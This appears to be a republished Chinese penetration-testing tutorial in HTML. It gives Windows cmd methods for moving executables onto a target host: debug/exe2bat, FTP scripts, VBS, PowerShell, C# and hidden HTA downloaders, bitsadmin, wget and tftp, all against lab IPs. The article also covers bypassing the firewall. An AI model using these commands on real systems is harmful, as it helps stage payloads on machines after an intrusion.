@@ -1,0 +1,396 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>cmd上传文件的N种方法</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>cmd上传文件的N种方法</h1>
+
+<div class="meta">
+
+作者：接地气
+
+<br>
+
+发布时间：2016-12-14 16:51:06
+
+<br>
+
+浏览：13692
+
+&nbsp;&nbsp;
+
+评论：28
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">cmd上传文件的N种方法</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-12-14 16:51:06</span>
+<span class="meta_comments"><a href="articles-37253.html#comments">28</a></span>
+                        <span class="meta_author"><a href="members-profile-7649.html" title="接地气" rel="author" class="article-meta-data"><i class="fa fa-user"></i>接地气</a></span>
+                        <span class="meta_eyes">13692</span>
+                        <span class="meta_thumbs_up">6</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+注:转载文，旨在技术交流 如果侵犯某方权益，请联系删除。<br>
+<br>
+【序】<br>
+老君推荐的好文，大家一起分享下。<br>
+我百度看了下，不少社区都有这篇文章，很全面。<br>
+<br>
+<strong><font color="Red">0x00 前言</font></strong><br>
+在渗透测试的过程中，常常需要向目标主机上传文件。所以本文就对该技巧做一下总结。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/1612141632b3a74a456a3cd69d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/1612141632b3a74a456a3cd69d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font color="Red">0x02 测试环境</font></strong><br>
+<div class="quote"><blockquote>&nbsp; &nbsp;OS：Win7 x86</blockquote></div><br>
+
+<br>
+
+<br>
+<strong><font color="Red">0x03 通用上传方法</font></strong><br>
+<br>
+<strong>&nbsp;&nbsp;1、debug</strong><br>
+<br>
+debug是一个程序调试工具，功能包括：<br>
+<div class="quote"><blockquote>· 直接输入，更改，跟踪，运行汇编语言源程序<br>
+<br>
+· 观察操作系统的内容<br>
+<br>
+· 查看ROM BIOS的内容<br>
+<br>
+· 观察更改RAM内部的设置值<br>
+<br>
+· 以扇区或文件的方式读写软盘数据</blockquote></div><br>
+
+<br>
+
+<br>
+<font color="Red">特别的是它还有一个功能可以将十六进制代码转换为可执行文件：</font><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/1612141632c1662803558acc97.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/1612141632c1662803558acc97.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<br>
+<strong><font size="3"><font color="SeaGreen">结合本文的目标，思路如下：</font></font></strong><div id="code4"><pre><code>1.把需要上传的exe转换成十六进制hex的形式<br>
+<br>
+2.通过echo命令将hex代码写入文件<br>
+<br>
+3.使用debug功能将hex代码还原出exe文件</code></pre></div><strong><font size="3">实际测试：</font></strong><br>
+<br>
+kali中的exe2bat.exe提供了这个功能，位于 /usr/share/windows-binaries<br>
+<br>
+如图3<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/1612141632d9bd551db74f853a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/1612141632d9bd551db74f853a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<strong><font size="3">操作步骤：</font></strong><br>
+kali：如图4<div id="code5"><pre><code>cd /usr/share/windows-binaries<br>
+<br>
+wine exe2bat.exe ssss2.exe ssss2.txt</code></pre></div>执行后会生成ssss2.txt，将里面的内容复制粘贴到cmd命令行下依次执行<br>
+<br>
+<br>
+执行后会生成1.dll、123.hex、ssss.exe<br>
+<br>
+如图4<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/16121416322ecc0ac779b09af8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/16121416322ecc0ac779b09af8.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+注：<br>
+<br>
+<font color="Red">exe2bat不支持大于64kb的文件</font><br>
+<br>
+如图5<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/16121416324adb1e24173ee4e1.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/16121416324adb1e24173ee4e1.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<br>
+<br>
+<strong>&nbsp;&nbsp;2、ftp</strong><br>
+<br>
+搭建好ftp服务器：<br>
+<br>
+ip:192.168.174.151<br>
+文件:ssss2.exe<br>
+<br>
+<br>
+按顺序执行如下代码即可通过ftp来下载文件<br>
+<br>
+cmd：<div id="code6"><pre><code>echo open 192.168.174.151 21&gt; ftp.txt<br>
+echo ftp&gt;&gt; ftp.txt<br>
+echo bin &gt;&gt; ftp.txt<br>
+echo ftp&gt;&gt; ftp.txt<br>
+echo GET ssss2.exe &gt;&gt; ftp.txt<br>
+ftp -s:ftp.txt</code></pre></div>如图6<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/1612141632d27dab3e8d714a1c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/1612141632d27dab3e8d714a1c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+注：<br>
+<br>
+<font color="Red"><strong>初次使用ftp下载防火墙会弹框拦截，使用前记得要先添加防火墙规则</strong></font><br>
+<br>
+<br>
+<br>
+<br>
+<strong>&nbsp;&nbsp;3、vbs</strong><br>
+<br>
+vbs downloader,使用msxml2.xmlhttp和adodb.stream对象<br>
+<br>
+如下代码保存为.vbs文件：<div id="code0"><pre><code class="vb">Set Post = CreateObject("Msxml2.XMLHTTP")<br>
+Set Shell = CreateObject("Wscript.Shell")<br>
+Post.Open "GET","http://192.168.174.145/ssss2.exe",0<br>
+Post.Send()<br>
+Set aGet = CreateObject("ADODB.Stream")<br>
+aGet.Mode = 3<br>
+aGet.Type = 1<br>
+aGet.Open()<br>
+aGet.Write(Post.responseBody)<br>
+aGet.SaveToFile "C:\test\update\ssss2.exe",2</code></pre></div>对应到cmd下的命令为：<div id="code7"><pre><code>echo Set Post = CreateObject("Msxml2.XMLHTTP") &gt;&gt;download.vbs<br>
+echo Set Shell = CreateObject("Wscript.Shell") &gt;&gt;download.vbs<br>
+echo Post.Open "GET","http://192.168.174.145/ssss2.exe",0 &gt;&gt;download.vbs<br>
+echo Post.Send() &gt;&gt;download.vbs<br>
+echo Set aGet = CreateObject("ADODB.Stream") &gt;&gt;download.vbs<br>
+echo aGet.Mode = 3 &gt;&gt;download.vbs<br>
+echo aGet.Type = 1 &gt;&gt;download.vbs<br>
+echo aGet.Open() &gt;&gt;download.vbs<br>
+echo aGet.Write(Post.responseBody) &gt;&gt;download.vbs<br>
+echo aGet.SaveToFile "C:\test\update\ssss2.exe",2 &gt;&gt;download.vbs</code></pre></div>按顺序依次执行后会生成download.vbs，然后执行download.vbs即可实现下载ssss2.exe<br>
+<br>
+<br>
+<br>
+<br>
+<strong>&nbsp;&nbsp;4、powershell</strong><br>
+<br>
+cmd：<div id="code8"><pre><code>powershell (new-object System.Net.WebClient).DownloadFile( 'http://192.168.174.145/ssss2.exe','C:\test\update\ssss2.exe')</code></pre></div><strong>&nbsp;&nbsp;5、csc</strong><br>
+<br>
+<font color="SeaGreen"><font size="3">csc.exe是微软.NET Framework 中的C#编译器，Windows系统中默认包含，可在命令行下将cs文件编译成exe</font></font><br>
+<br>
+c# downloader的代码为：<div id="code1"><pre><code class="csharp">using System.Net;<br>
+namespace downloader<br>
+{<br>
+&nbsp; &nbsp; class Program<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;static void Main(string[] args)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;WebClient client = new WebClient();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;string URLAddress = @"http://192.168.174.145/ssss2.exe";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;string receivePath = @"C:\test\update\";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;client.DownloadFile(URLAddress, receivePath + System.IO.Path.GetFileName<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;(URLAddress));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+}</code></pre></div><font color="Red">使用echo将代码依次写入文件download.cs中，然后调用csc.exe编译cs文件</font><br>
+<br>
+<br>
+执行<div id="code9"><pre><code>C:\Windows\Microsoft.NET\Framework\v2.0.50727\csc.exe /out:C:\tes<br>
+t\update\download.exe C:\test\update\download.cs</code></pre></div>如图7成功生成download.exe<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/1612141632bdc3271a0b3d38d9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/1612141632bdc3271a0b3d38d9.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<br>
+<br>
+<strong>&nbsp;&nbsp;6、hta</strong><br>
+<br>
+添加最小化和自动退出hta程序的功能，执行过程中会最小化hta窗口，下载文件结束后自动退出hta程序<br>
+<br>
+以下代码保存为.hta文件：<div id="code2"><pre><code class="javascript">&lt;html&gt;<br>
+&lt;head&gt;<br>
+&lt;script&gt;<br>
+var Object = new ActiveXObject("MSXML2.XMLHTTP");<br>
+Object.open("GET","http://192.168.174.145/ssss2.exe",false);<br>
+Object.send();<br>
+if (Object.Status == 200)<br>
+{<br>
+&nbsp; &nbsp; var Stream = new ActiveXObject("ADODB.Stream");<br>
+&nbsp; &nbsp; Stream.Open();<br>
+&nbsp; &nbsp; Stream.Type = 1;<br>
+&nbsp; &nbsp; Stream.Write(Object.ResponseBody);<br>
+&nbsp; &nbsp; Stream.SaveToFile("C:\\test\\update\\ssss2.exe", 2);<br>
+&nbsp; &nbsp; Stream.Close();<br>
+}<br>
+window.close();<br>
+&lt;/script&gt;<br>
+&lt;HTA:APPLICATION ID="test"<br>
+WINDOWSTATE = "minimize"&gt;<br>
+&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&lt;/body&gt;&nbsp;&nbsp;<br>
+&lt;/html&gt;</code></pre></div><strong> 7、bitsadmin</strong><br>
+<br>
+bitsadmin是一个命令行工具，可用于创建下载或上传工作和监测其进展情况。xp以后的Windows系统自带<br>
+<br>
+<br>
+使用方法：<br>
+<br>
+cmd下：<div id="code10"><pre><code>bitsadmin /transfer n http://download.sysinternals.com/files/PSTools.zip&nbsp;&nbsp;C:\test\update\PSTools.zip </code></pre></div>下载成功如图8：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/16121416324f3c5aa5a81ed475.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/16121416324f3c5aa5a81ed475.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+注：<br>
+<br>
+<br>
+不支持https、ftp协议<br>
+<br>
+使用kali的simplehttpserver作服务器会报错<br>
+<br>
+<br>
+<br>
+<strong>0x04 <font size="4">补充上传方法</font></strong><br>
+<br>
+以上均为系统默认包含的程序，结合以上方法并借助于第三方工具也能够实现功能<br>
+<br>
+这里介绍的思路是可先通过bitsadmin来下载第三方工具，然后利用第三方工具进行传输文件<br>
+<br>
+<br>
+ <strong> 1、wget：</strong><div id="code11"><pre><code>bitsadmin /transfer n http://www.interlog.com/~tcharron/wgetwin-1_5_3_1-binary.zip&nbsp;&nbsp;C:\test\update\wget.zip</code></pre></div>运行后会下载wget的压缩包wget.zip<br>
+<br>
+<br>
+注：<br>
+<br>
+Windows系统默认不包含解压缩zip文件的命令，但是可以通过vbs来实现解压缩zip文件<br>
+<br>
+vbs实现解压缩：<br>
+<br>
+以下代码保存为.vbs文件：<div id="code3"><pre><code class="vb">UnZip "C:\test\update\wget.zip","C:\test\update\wget\"<br>
+Sub UnZip(ByVal myZipFile, ByVal myTargetDir)<br>
+&nbsp; &nbsp; Set fso = CreateObject("Scripting.FileSystemObject")<br>
+&nbsp; &nbsp; If NOT fso.FileExists(myZipFile) Then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Exit Sub<br>
+&nbsp; &nbsp; ElseIf fso.GetExtensionName(myZipFile) &lt;&gt; "zip" Then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Exit Sub<br>
+&nbsp; &nbsp; ElseIf NOT fso.FolderExists(myTargetDir) Then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fso.CreateFolder(myTargetDir)<br>
+&nbsp; &nbsp; End If<br>
+&nbsp; &nbsp; Set objShell = CreateObject("Shell.Application")<br>
+&nbsp; &nbsp; Set objSource = objShell.NameSpace(myZipFile)<br>
+&nbsp; &nbsp; Set objFolderItem = objSource.Items()<br>
+&nbsp; &nbsp; Set objTarget = objShell.NameSpace(myTargetDir)<br>
+&nbsp; &nbsp; intOptions = 256<br>
+&nbsp; &nbsp; objTarget.CopyHere objFolderItem, intOptions<br>
+End Sub</code></pre></div>代码来自于<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdemon.tw%2Fprogramming%2Fvbs-unzip-file.html" target="_blank">http://demon.tw/programming/vbs-unzip-file.html</a><br>
+<br>
+<br>
+成功解压缩后就可通过wget.exe来传输文件<div id="code12"><pre><code>C:\test\update\wget\wget.exe http://192.168.174.145/ssss2.exe</code></pre></div>如图9<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/161214163272956b84ac7ed6ad.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/161214163272956b84ac7ed6ad.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<br>
+<br>
+<strong>&nbsp;&nbsp;2、ftfp</strong><br>
+<br>
+思路同上，先通过bitsadmin下载tftp.exe，然后利用tftp传输文件<div id="code13"><pre><code>bitsadmin /transfer n http://www.winagents.com/downloads/tftp.exe C:\test\update\tftp.exe</code></pre></div>下载成功后利用tftp传输文件：<div id="code14"><pre><code>tftp -i 192.168.174.151 GET tftp\ssss2.exe C:\test\update\ssss2.exe</code></pre></div>注：<br>
+<br>
+<br>
+默认防火墙会拦截<br>
+<br>
+关掉防火墙或者添加规则即可<br>
+<br>
+如图10<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/16121416325f3d0f7228786276.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/16121416325f3d0f7228786276.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<strong><font size="4"><font color="Red">0x05 小结</font></font></strong><br>
+<br>
+<font color="SeaGreen"><font size="4"><strong><font face="黑体 ">本文对一些常用的通过cmd来传输文件的技巧做了整理，侧重于介绍其中较为通用简便的方法，所以并未介绍其他需要配置开发环境的实现方法，如Python、Ruby、Php等</font></strong></font></font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/76/49_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7649.html"><span>接地气</span></a><span class="posts">75篇文章</span><span class="posts">750篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">V:xss_sqlmap Q:1704292887<br>
+欢迎交流，请备注来源！</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
